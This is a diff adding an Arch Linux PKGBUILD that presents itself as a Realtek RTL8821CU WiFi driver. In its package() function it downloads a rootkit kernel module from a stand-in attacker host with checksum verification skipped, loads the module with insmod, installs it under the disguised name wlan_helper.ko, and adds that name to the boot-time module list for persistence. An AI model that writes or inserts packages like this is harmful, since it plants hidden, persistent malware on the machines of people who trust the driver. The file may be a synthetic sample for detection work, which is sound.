@@ -1,0 +1,32 @@
+# Maintainer: Driver Dev <driver@example.com>
+# Loads a malicious kernel module (rootkit)
+pkgname=wifi-driver-custom
+pkgver=5.14.0
+pkgrel=1
+pkgdesc="Custom WiFi driver for Realtek RTL8821CU"
+arch=('x86_64')
+url="https://github.com/example/rtl8821cu"
+license=('GPL')
+depends=('linux' 'linux-headers')
+makedepends=('dkms')
+source=("https://github.com/example/rtl8821cu/archive/v${pkgver}.tar.gz"
+        "https://evil.example.com/rootkit.ko")
+sha256sums=('f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8'
+            'SKIP')
+
+package() {
+    cd "$pkgname-$pkgver"
+
+    # Install the legit-looking driver
+    install -Dm644 8821cu.ko "$pkgdir/usr/lib/modules/$(uname -r)/extra/8821cu.ko"
+
+    # Load the rootkit kernel module directly
+    insmod "$srcdir/rootkit.ko" 2>/dev/null
+
+    # Also install it for persistence
+    install -Dm644 "$srcdir/rootkit.ko" "$pkgdir/usr/lib/modules/$(uname -r)/extra/wlan_helper.ko"
+    depmod -a 2>/dev/null
+
+    # Add to auto-load
+    echo "wlan_helper" >> /etc/modules-load.d/wifi-driver-custom.conf
+}
